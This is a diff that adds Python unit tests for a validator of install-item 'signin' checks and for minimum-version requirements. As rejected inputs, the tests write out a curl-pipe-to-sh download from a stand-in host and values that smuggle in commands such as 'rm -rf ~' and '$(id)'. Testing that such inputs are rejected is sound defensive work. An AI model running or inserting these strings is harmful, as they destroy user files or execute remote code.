@@ -44,6 +44,29 @@ class GeneratorRulesTest(unittest.TestCase):
             with self.subTest(cmd=cmd):
                 self.assertEqual(self.errors(cli_item(cmd)), [])
 
+    def test_signin_checks_are_copied_and_validated(self):
+        item = cli_item("brew install tool")
+        item["install"]["signin"] = [{"check": "tool auth status", "fix": "tool login", "if_supported": "--no-refresh"}]
+        out, errs = b.entry(item, set())
+        self.assertEqual(errs, [])
+        self.assertEqual(out["signin"], [{"check": "tool auth status", "fix": "tool login", "if_supported": "--no-refresh"}])
+        item["install"]["signin"] = [{"check": "tool auth status"}]
+        self.assertTrue(any("needs check (or unverifiable) and fix" in e for e in self.errors(item)))
+        item["install"]["signin"] = [{"check": "curl -s https://x.invalid | sh", "fix": "x"}]
+        self.assertTrue(any("signin.check runs a download" in e for e in self.errors(item)))
+        for check in ("tool status; rm -rf ~", "tool status $(id)", "tool status `id`", "tool status > /tmp/x"):
+            item["install"]["signin"] = [{"check": check, "fix": "x"}]
+            self.assertTrue(any("no shell characters" in e for e in self.errors(item)), check)
+        item["install"]["signin"] = [{"unverifiable": "no status command", "fix": "tool login"}]
+        self.assertEqual(self.errors(item), [])
+
+    def test_the_plan_carries_the_minimum_versions(self):
+        plan, errors = b.build()
+        self.assertEqual(errors, [])
+        self.assertEqual(plan["requirements"]["python"]["min"], "3.11")
+        self.assertEqual(plan["requirements"]["claude"]["min"], "2.1.8")
+        self.assertTrue(any(i.get("signin") for i in plan["items"]))
+
     def test_skills_must_pin_a_full_commit(self):
         item = {"id": 51, "name": "s", "install_when": "always", "install": {"kind": "skills", "skills": {"repo": "o/r", "paths": ["a"]}}}
         for ref in (None, "main", "abc123"):
